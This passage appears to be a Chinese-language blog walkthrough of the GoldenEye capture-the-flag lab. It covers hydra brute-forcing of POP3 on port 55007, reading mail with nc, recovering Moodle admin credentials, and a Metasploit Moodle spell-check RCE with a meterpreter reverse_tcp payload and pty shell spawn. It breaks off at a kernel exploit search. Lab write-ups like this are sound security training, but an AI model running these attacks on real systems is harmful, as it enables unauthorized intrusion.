+<p><img class="lazy" alt="源码注释" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/193a652001e240e6babc5c3c75a754cb~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=ZIB55X9%2BYBbUNGx6J3Q09583upE%3D"></p>
+<p>注释里写着提醒 Boris 改默认密码，下面还有一串 <code>&amp;#73;&amp;#110;&amp;#118;...</code> 开头的字符。这种一看就是 HTML 实体编码，丢进解码工具就行：</p>
+<pre><code class="hljs language-less" lang="less"><span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#73</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#110</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#118</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#105</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#110</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#99</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#105</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#98</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#108</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#101</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#72</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#97</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#99</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#107</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#51</span>;<span class="hljs-selector-tag">&amp;</span><span class="hljs-selector-id">#114</span>;
+→ <span class="hljs-selector-tag">InvincibleHack3r</span>
+</code></pre>
+<p><img class="lazy" alt="解码结果" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/4589e914b5464bc3ba6ae79bbae1eaa9~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=PdajEicVxem2b2cUCY%2F06LtM7XI%3D"></p>
+<p>顺手用 <code>boris / InvincibleHack3r</code> 登录进去了。能做的事不多，那就回头看那两个奇怪的端口——55007 尤其可疑。</p>
+<p>顺便说一句，注释里还有 "BTV Natalya says she can break your codes" 和 MIG 什么的，当时没太在意，后面才发现都是提示。靶场里的"废话"最好都翻译一遍。</p>
+<h2 data-id="heading-2">55007 端口：POP3 爆破</h2>
+<p>连上去看了下 banner，55007 跑的是 POP3：</p>
+<p><img class="lazy" alt="POP3" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/262cfa0f2f2241919879c3fff0851f9a~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=RrqiKPdn28DcDbF9yH6SeR6qDJg%3D"></p>
+<p>POP3 认证逻辑简单，很适合字典爆破。用户名从注释里凑：Boris、Natalya，再加上小写形式，vim 写进 name.txt：</p>
+<p><img class="lazy" alt="用户名字典" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/4ec241f55c89466f92a63a76765dbe48~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=Ui1MtL2AWjjgAArakU8DTtUTQ8o%3D"></p>
+<p><img class="lazy" alt="vim 写字典" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/c0f4d145e6bd49dba54c6fc0e85b7081~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=QpHaJENMAkoASYI7GnYE3EOvQzg%3D"></p>
+<p>爆破用 hydra，参数记不住就 <code>hydra -h</code>：</p>
+<pre><code class="hljs language-bash" lang="bash">hydra -L name.txt -P /usr/share/wordlists/fasttrack.txt -t 4 -vV 192.168.157.132 pop3
+</code></pre>
+<p>字典不用自己造，Kali 自带的 <code>/usr/share/wordlists</code> 就够。当年我真傻傻地一个一个翻目录，其实直接挑 fasttrack.txt 就行：</p>
+<p><img class="lazy" alt="wordlists" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/fc16495927954cdc9c72cd6afb80e96b~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=H65lkjWjYO43tovK%2B8eZY0kckrI%3D"></p>
+<p>很快爆出三组：Natalya、Boris / secret1!、Xenia / R3v0lu7!。</p>
+<p><img class="lazy" alt="爆破 Natalya" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/3027f6fdbc984b9e9bf4332118585a6c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=5kW6jLkGk7tP%2BI2ZFL3QlsxmyMU%3D"></p>
+<p><img class="lazy" alt="爆破 Boris" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/7dba2f33a1814feb8220943504c629a2~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=NGez1kemF8o9cASTAFWDFt5kjB4%3D"></p>
+<p><img class="lazy" alt="爆破 Xenia" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/8d6c514774ac445984847dfc38a432af~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=YtQxShS5Df3MHFglixh7Lea%2BBrQ%3D"></p>
+<h2 data-id="heading-3">邮箱里翻出内部域名</h2>
+<p>用 nc 手工连 55007，user、pass、list、retr 一条条来：</p>
+<pre><code class="hljs language-bash" lang="bash">nc 192.168.157.132 55007
++OK GoldenEye POP3 Electronic-Mail System
+user boris
+pass secret1!
+list
+retr 1
+</code></pre>
+<p>邮件一封封看下来，有一封说别用 IP 访问，要用内部域名 <code>severnaya-station.com/gnocertdir</code>：</p>
+<p><img class="lazy" alt="邮件里的域名" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/52b315c6aa884319b4709afa94314f0a~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=MMlFvOBJn5tdShG2SgUiXr3nuTU%3D"></p>
+<p>于是改 /etc/hosts：</p>
+<pre><code class="hljs language-bash" lang="bash"><span class="hljs-built_in">echo</span> <span class="hljs-string">"192.168.157.132  severnaya-station.com"</span> &gt;&gt; /etc/hosts
+</code></pre>
+<p><img class="lazy" alt="hosts" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/6c5c3151829c45359a7f3ad6e92dec6f~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=6X9iuUkDqTfTWPvMFz02ovVDoj0%3D"></p>
+<p>然后 Moodle 的站内消息里又翻到一封，Dr. Doak 说他的邮箱用户名是 doak：</p>
+<p><img class="lazy" alt="Doak 的消息" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/c25618dc03c942239b09a9d951716974~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=BbvezvxMKGiLdWKSWBtYBhCc6LY%3D"></p>
+<p>照方抓药再爆一次，doak / goat：</p>
+<p><img class="lazy" alt="爆破 doak" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/004a6a2bbcbf4c8188b280fe31d36d6c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=8QlQg%2ByyLooqgJEoNRLGmbH6BmU%3D"></p>
+<p>登上邮箱，邮件正文直接把另一个账号交出来了，dr_doak / 4England!：</p>
+<p><img class="lazy" alt="邮件里的 dr_doak" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/fb0e79693e8a4ed69a175956ce0e3039~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=du%2B%2BnAv2u6jsucUNDkfD0aOpw6o%3D"></p>
+<h2 data-id="heading-4">Moodle 后台和图片属性</h2>
+<p>用 dr_doak 登录 Moodle，My private files 里有个叫 "for james" 的文件，打开是给 007 的留言：</p>
+<p><img class="lazy" alt="Dr Doak 登录" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/e3bc0eeb54e74f15b55a583c50772b52~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=dP%2FahQNwihykobWZkDUL%2F4eTSVQ%3D"></p>
+<p><img class="lazy" alt="for james" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/5987e7690c1748f0afd2d45287f3dad3~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=MPoat0UU3MT%2BNUsp1P1iVLBzet4%3D"></p>
+<p>里面说 admin 凭证是明文抓到的，还给出了路径 <code>/dir007key/for-007.jpg</code>。把路径拼到 URL 后面下载下来，就是张 Doak 博士拿枪的剧照：</p>
+<p><img class="lazy" alt="for-007.jpg" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/cd73b92ad2f4421eb582656db20cd690~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=seYTStrFW%2BuRoYnoVZ6Vnbzj8UQ%3D"></p>
+<p>图上看不出什么，但这类题"看图没信息"基本就是在暗示看属性。主题字段里果然有一段 Base64：</p>
+<p><img class="lazy" alt="图片属性" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/ae0a626c01b041dc8dab5c5f932925e3~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=M4Tk%2FAyakQX%2BbSTV4iMln0njNvo%3D"></p>
+<p>解码得到 xWinter1995!，这就是 admin 的密码。顺便看了下版本，Moodle 2.2.3，后面选 exploit 要用：</p>
+<p><img class="lazy" alt="Base64 解码" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/dc4d712b13a44ab99a38b9972f2e1345~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=2lclzaQes9bIYtP1DglnbmidVWQ%3D"></p>
+<p><img class="lazy" alt="版本号" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/bb690d3482294371b6cd9fee79aa333f~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=zi0Y8jFhMwWrBm9J6WNIh2N%2BfzE%3D"></p>
+<h2 data-id="heading-5">Getshell</h2>
+<p>msfconsole 开起来，search moodle：</p>
+<pre><code class="hljs language-bash" lang="bash">msfconsole
+msf &gt; search moodle
+<span class="hljs-comment"># exploit/multi/http/moodle_admin_shell_upload</span>
+<span class="hljs-comment"># exploit/multi/http/moodle_spelling_binary_rce</span>
+</code></pre>
+<p><img class="lazy" alt="msfconsole" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/e1f4db168c304b64a8f4146ce19f68bc~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=YyN%2Bw74XDWS9jygu75ekGa%2BhX9w%3D"></p>
+<p><img class="lazy" alt="搜索模块" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/f30ca32f40b14c679628e9336b906c34~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=q2Vo2nff3%2F7GeG6zIyzHcBFHbXE%3D"></p>
+<p>用的是第二个拼写检查 RCE。进去 show options，把靶机、本机、账号密码、路径、payload 都设好：</p>
+<pre><code class="hljs language-text" lang="text">use exploit/multi/http/moodle_spelling_binary_rce
+set RHOSTS 192.168.157.132
+set LHOST  192.168.157.133
+set USERNAME admin
+set PASSWORD xWinter1995!
+set TARGETURI /gnocertdir/
+set PAYLOAD linux/x86/meterpreter/reverse_tcp
+run
+</code></pre>
+<p><img class="lazy" alt="配置参数" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/6a128d4469824afa9d2ed0d2d1cbe3ad~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=vCEdGJYwDVUT1OxbPPoAKiGkpOY%3D"></p>
+<p>这里卡了一下。提示要改 HTML 的语言和版本跟目标一致，具体是在后台 TinyMCE HTML editor 里把 Spell engine 改成 PSpellShell，改完再回去触发：</p>
+<p><img class="lazy" alt="TinyMCE 设置" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/035cc875bd8941a9ad632c3ce2643990~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=lW%2BUJjJNSm%2BXlmzjiIdYApwYVeI%3D"></p>
+<p>拿到 meterpreter 后第一件事是转成交互式 shell：</p>
+<pre><code class="hljs language-bash" lang="bash">python -c <span class="hljs-string">'import pty;pty.spawn("/bin/bash")'</span>
+</code></pre>
+<p>这条命令太容易忘，单独记一笔。现在是 www-data 权限。</p>
+<h2 data-id="heading-6">提权</h2>
+<p>uname 看一下内核：</p>
+<pre><code class="hljs language-bash" lang="bash"><span class="hljs-built_in">uname</span> -a
+<span class="hljs-comment"># Linux ubuntu 3.13.0-32-generic #57-Ubuntu SMP ... x86_64</span>
+</code></pre>
+<p><img class="lazy" alt="uname" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/3427c8101a11411db6176727eb92a0c6~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=2RgH%2BWNQOmNnNadvGRVbok%2BWxxg%3D"></p>
+<p>searchsploit 找到 37292.c，是内核本地提权：</p>
